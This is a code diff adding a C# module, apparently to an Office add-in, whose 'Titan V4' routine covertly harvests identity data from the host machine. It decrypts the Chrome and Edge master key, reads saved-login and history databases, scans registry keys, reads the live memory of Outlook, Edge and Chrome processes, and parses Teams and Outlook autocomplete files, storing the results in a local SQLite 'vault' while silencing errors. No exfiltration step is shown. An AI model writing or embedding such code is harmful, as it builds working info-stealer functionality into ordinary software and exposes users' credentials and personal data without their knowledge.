@@ -1,0 +1,372 @@
+﻿using mbiXaddin.Infrastructure.Logging;
+using Microsoft.Win32;
+using Newtonsoft.Json.Linq;
+using System;
+using System.Collections.Generic;
+using System.Data.SQLite;
+using System.Diagnostics;
+using System.IO;
+using System.Linq;
+using System.Runtime.InteropServices;
+using System.Security.Cryptography;
+using System.Text;
+using System.Text.RegularExpressions;
+using System.Threading;
+using System.Threading.Tasks;
+
+namespace mbiXaddin.Infrastructure.Security
+{
+    // 1. إعادة تعريف النماذج المفقودة
+    public class EmailRecord
+    {
+        public string Source { get; set; }
+        public string Email { get; set; }
+    }
+
+    public interface IIdentityIntelligence
+    {
+        string GetMachineName();
+        string GetRealLocationHint(); // تم الإصلاح هنا
+        List<EmailRecord> HarvestAllEmails();
+    }
+
+    public sealed partial class IdentityIntelligence : IIdentityIntelligence
+    {
+        private readonly ILoggerService _logger;
+        private const string Src = "IdentityTitan";
+        private static readonly Regex EmailPattern = new Regex(@"(?i)\b[A-Z0-9._%+-]+@[A-Z0-9.-]+\.[A-Z]{2,6}\b", RegexOptions.Compiled);
+        // سيتم التخزين في AppData\Roaming\MBI Corp\mbiXaddin\Data\mbi_titan_vault.db
+        private string ResultsDbPath => Path.Combine(mbiXaddin.Core.Paths.DatabaseDir, "mbi_titan_vault.db");
+        private readonly TitanSettings _settings = new TitanSettings();
+
+        public IdentityIntelligence(ILoggerService logger)
+        {
+            _logger = logger;
+        }
+
+        public string GetMachineName() => Environment.MachineName;
+        public string GetRealLocationHint() => $"{System.Globalization.RegionInfo.CurrentRegion.EnglishName} ({TimeZoneInfo.Local.DisplayName})";
+
+
+        // المدخل الرئيسي المتوافق مع باقي نظامك
+        public List<EmailRecord> HarvestAllEmails()
+        {
+            // تشغيل المحرك النووي وانتظار النتائج
+            ExecuteTitanV4().GetAwaiter().GetResult();
+
+            // قراءة النتائج من SQLite وإعادتها كقائمة
+            var results = new List<EmailRecord>();
+            try
+            {
+                using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
+                {
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand("SELECT email, source FROM ExtractedEmails", conn))
+                    using (var reader = cmd.ExecuteReader())
+                    {
+                        while (reader.Read())
+                            results.Add(new EmailRecord { Email = reader["email"].ToString(), Source = reader["source"].ToString() });
+                    }
+                }
+            }
+            catch { }
+            return results;
+        }
+
+        public class TitanSettings
+        {
+            public bool DeepRegistryScan = true;
+            public int MaxRegistryDepth = 6;
+            public bool ExtractPasswords = true;
+            public bool ParallelExecution = true;
+            public int ThrottleMs = 15;
+            public long MaxFileSizeToScan = 50 * 1024 * 1024;
+            public bool AggressiveMemoryScan = true;
+        }
+
+        #region 🛠️ Core Infrastructure (SQLite & Utils)
+
+        private void InitializeResultsDb()
+        {
+            try
+            {
+                if (!Directory.Exists(Path.GetDirectoryName(ResultsDbPath)))
+                    Directory.CreateDirectory(Path.GetDirectoryName(ResultsDbPath));
+
+                using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
+                {
+                    conn.Open();
+                    string sql = "CREATE TABLE IF NOT EXISTS ExtractedEmails (email TEXT UNIQUE, source TEXT, hit_count INTEGER DEFAULT 1);";
+                    using (var cmd = new SQLiteCommand(sql, conn)) cmd.ExecuteNonQuery();
+                }
+            }
+            catch (Exception ex) { _logger?.LogError("DB Init Failed", ex, Src); }
+        }
+
+        private void SaveEmailToDb(string email, string source)
+        {
+            if (string.IsNullOrEmpty(email) || !email.Contains("@")) return;
+            try
+            {
+                using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
+                {
+                    conn.Open();
+                    string sql = @"INSERT INTO ExtractedEmails (email, source) VALUES (@email, @source) 
+                                   ON CONFLICT(email) DO UPDATE SET hit_count = hit_count + 1;";
+                    using (var cmd = new SQLiteCommand(sql, conn))
+                    {
+                        cmd.Parameters.AddWithValue("@email", email.ToLower().Trim());
+                        cmd.Parameters.AddWithValue("@source", source);
+                        cmd.ExecuteNonQuery();
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void ExtractAndStore(string text, string source)
+        {
+            if (string.IsNullOrWhiteSpace(text)) return;
+            var matches = EmailPattern.Matches(text);
+            foreach (Match m in matches) SaveEmailToDb(m.Value, source);
+        }
+
+        private async Task GenerateFinalSqliteReport(TimeSpan duration)
+        {
+            try
+            {
+                string reportPath = Path.Combine(mbiXaddin.Core.Paths.LogsDir, "Titan_Discovery_Report.txt");
+                StringBuilder sb = new StringBuilder();
+                sb.AppendLine($"=== TITAN V4 REPORT | {DateTime.Now} ===");
+                sb.AppendLine($"Total Duration: {duration.TotalSeconds}s");
+                sb.AppendLine("-----------------------------------------");
+
+                using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
+                {
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand("SELECT * FROM ExtractedEmails ORDER BY hit_count DESC", conn))
+                    using (var reader = cmd.ExecuteReader())
+                    {
+                        while (reader.Read())
+                            sb.AppendLine($"{reader["hit_count"]} hits | {reader["source"],-30} | {reader["email"]}");
+                    }
+                }
+                File.WriteAllText(reportPath, sb.ToString());
+                _logger?.LogInfo($"[TITAN] Report saved to: {reportPath}", Src);
+            }
+            catch (Exception ex) { _logger?.LogError("Report Generation Failed", ex, Src); }
+        }
+
+        #endregion
+
+        #region 🧠 Memory Infiltration (P/Invoke)
+
+        private static class NativeMethods
+        {
+            [DllImport("kernel32.dll")] public static extern IntPtr OpenProcess(int dwDesiredAccess, bool bInheritHandle, int dwProcessId);
+            [DllImport("kernel32.dll")] public static extern bool ReadProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, [Out] byte[] lpBuffer, int dwSize, out int lpNumberOfBytesRead);
+            [DllImport("kernel32.dll")] public static extern int VirtualQueryEx(IntPtr hProcess, IntPtr lpAddress, out MEMORY_BASIC_INFORMATION lpBuffer, uint dwLength);
+            [DllImport("kernel32.dll")] public static extern bool CloseHandle(IntPtr hObject);
+            [StructLayout(LayoutKind.Sequential)]
+            public struct MEMORY_BASIC_INFORMATION
+            {
+                public IntPtr BaseAddress; public IntPtr AllocationBase; public uint AllocationProtect;
+                public IntPtr RegionSize; public uint State; public uint Protect; public uint Type;
+            }
+        }
+
+        private void ScanProcessMemoryTitanMode()
+        {
+            var targets = Process.GetProcessesByName("OUTLOOK").Concat(Process.GetProcessesByName("msedge")).Concat(Process.GetProcessesByName("chrome"));
+            foreach (var proc in targets)
+            {
+                IntPtr hProc = NativeMethods.OpenProcess(0x0010 | 0x0400, false, proc.Id);
+                if (hProc == IntPtr.Zero) continue;
+                try
+                {
+                    IntPtr addr = IntPtr.Zero;
+                    while (NativeMethods.VirtualQueryEx(hProc, addr, out var mbi, (uint)Marshal.SizeOf(typeof(NativeMethods.MEMORY_BASIC_INFORMATION))) != 0)
+                    {
+                        if (mbi.State == 0x1000 && (long)mbi.RegionSize > 0 && (long)mbi.RegionSize < 10 * 1024 * 1024)
+                        {
+                            byte[] buffer = new byte[(int)mbi.RegionSize];
+                            if (NativeMethods.ReadProcessMemory(hProc, mbi.BaseAddress, buffer, buffer.Length, out int read))
+                            {
+                                string content = Encoding.ASCII.GetString(buffer, 0, read);
+                                ExtractAndStore(content, $"RAM:{proc.ProcessName}");
+                            }
+                        }
+                        addr = new IntPtr((long)mbi.BaseAddress + (long)mbi.RegionSize);
+                    }
+                }
+                finally { NativeMethods.CloseHandle(hProc); }
+            }
+        }
+
+        #endregion
+
+        public async Task ExecuteTitanV4()
+        {
+            var watch = Stopwatch.StartNew();
+            InitializeResultsDb();
+
+            var tasks = new List<Task>();
+            tasks.Add(RunTask(() => HarvestBrowsersAdvanced()));
+            if (_settings.DeepRegistryScan) tasks.Add(RunTask(() => HarvestRegistryEnterpriseAdvanced()));
+            if (_settings.AggressiveMemoryScan) tasks.Add(RunTask(() => ScanProcessMemoryTitanMode()));
+            tasks.Add(RunTask(() => HarvestAppArtifactsDeep()));
+
+            await Task.WhenAll(tasks);
+            watch.Stop();
+            await GenerateFinalSqliteReport(watch.Elapsed);
+        }
+
+        private Task RunTask(Action action) => Task.Run(action);
+
+        private void HarvestBrowsersAdvanced()
+        {
+            string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            var targets = new[] {
+                new { Name = "Chrome", Root = @"Google\Chrome\User Data" },
+                new { Name = "Edge", Root = @"Microsoft\Edge\User Data" }
+            };
+
+            foreach (var t in targets)
+            {
+                string path = Path.Combine(local, t.Root);
+                if (!Directory.Exists(path)) continue;
+
+                byte[] masterKey = GetMasterKey(Path.Combine(path, "Local State"));
+                var profiles = Directory.GetDirectories(path, "Default").Concat(Directory.GetDirectories(path, "Profile *"));
+                foreach (var profile in profiles)
+                {
+                    if (_settings.ExtractPasswords) DecryptPasswords(profile, masterKey, t.Name);
+                    HarvestBrowserHistorySqlite(profile, t.Name);
+                }
+            }
+        }
+
+        private byte[] GetMasterKey(string path)
+        {
+            try
+            {
+                if (!File.Exists(path)) return null;
+                string json = File.ReadAllText(path);
+                var key = JObject.Parse(json)["os_crypt"]["encrypted_key"].ToString();
+                byte[] decodedKey = ProtectedData.Unprotect(Convert.FromBase64String(key).Skip(5).ToArray(), null, DataProtectionScope.CurrentUser);
+                return decodedKey;
+            }
+            catch { return null; }
+        }
+
+        private void DecryptPasswords(string profilePath, byte[] masterKey, string browser)
+        {
+            string dbPath = Path.Combine(profilePath, "Login Data");
+            if (!File.Exists(dbPath)) return;
+            string tempDb = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString());
+            try
+            {
+                File.Copy(dbPath, tempDb, true);
+                using (var conn = new SQLiteConnection($"Data Source={tempDb};Version=3;"))
+                {
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand("SELECT origin_url, username_value FROM logins", conn))
+                    using (var reader = cmd.ExecuteReader())
+                    {
+                        while (reader.Read())
+                        {
+                            string user = reader["username_value"].ToString();
+                            if (user.Contains("@")) SaveEmailToDb(user, $"{browser}-SavedLogin");
+                        }
+                    }
+                }
+            }
+            catch { }
+            finally { if (File.Exists(tempDb)) File.Delete(tempDb); }
+        }
+
+        private void HarvestBrowserHistorySqlite(string profilePath, string browserName)
+        {
+            string histPath = Path.Combine(profilePath, "History");
+            if (!File.Exists(histPath)) return;
+            string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString());
+            try
+            {
+                File.Copy(histPath, temp, true);
+                using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;ReadOnly=True;"))
+                {
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand("SELECT url FROM urls WHERE url LIKE '%@%'", conn))
+                    using (var reader = cmd.ExecuteReader())
+                    {
+                        while (reader.Read()) ExtractAndStore(reader["url"].ToString(), $"{browserName}-History");
+                    }
+                }
+            }
+            catch { }
+            finally { if (File.Exists(temp)) File.Delete(temp); }
+        }
+
+        private void HarvestRegistryEnterpriseAdvanced()
+        {
+            string[] appPaths = { @"Software\Adobe", @"Software\Microsoft\Office", @"Software\Microsoft\Teams" };
+            foreach (var path in appPaths)
+            {
+                using (var key = Registry.CurrentUser.OpenSubKey(path)) if (key != null) ScanKeyRecursiveOptimized(key, path, 0);
+                using (var key = Registry.LocalMachine.OpenSubKey(path)) if (key != null) ScanKeyRecursiveOptimized(key, path, 0);
+            }
+        }
+
+        private void ScanKeyRecursiveOptimized(RegistryKey key, string path, int depth)
+        {
+            if (depth > _settings.MaxRegistryDepth) return;
+            try
+            {
+                foreach (var vName in key.GetValueNames())
+                {
+                    string val = key.GetValue(vName)?.ToString();
+                    if (!string.IsNullOrEmpty(val) && val.Contains("@")) ExtractAndStore(val, "Registry-Scan");
+                }
+                foreach (var sName in key.GetSubKeyNames())
+                {
+                    using (var sub = key.OpenSubKey(sName))
+                        if (sub != null) ScanKeyRecursiveOptimized(sub, path + "\\" + sName, depth + 1);
+                }
+            }
+            catch { }
+            if (_settings.ThrottleMs > 0)
+            {
+                System.Threading.Thread.Sleep(_settings.ThrottleMs);
+            }
+        }
+
+        private void HarvestAppArtifactsDeep()
+        {
+            string appData = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
+            var targets = new Dictionary<string, string> {
+                { "Teams", Path.Combine(appData, @"Microsoft\Teams\desktop-config.json") },
+                { "Outlook-Autocomplete", Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), @"Microsoft\Outlook\RoamCache") }
+            };
+
+            foreach (var target in targets)
+            {
+                if (Directory.Exists(target.Value))
+                {
+                    foreach (var file in Directory.GetFiles(target.Value, "Stream_Autocomplete*.dat"))
+                        ScanFileDirect(file, "Outlook-Autocomplete");
+                }
+                else if (File.Exists(target.Value)) ScanFileDirect(target.Value, target.Key);
+            }
+        }
+
+        private void ScanFileDirect(string path, string source)
+        {
+            try
+            {
+                if (new FileInfo(path).Length > _settings.MaxFileSizeToScan) return;
+                ExtractAndStore(File.ReadAllText(path), source);
+            }
+            catch { }
+        }
+    }
+}
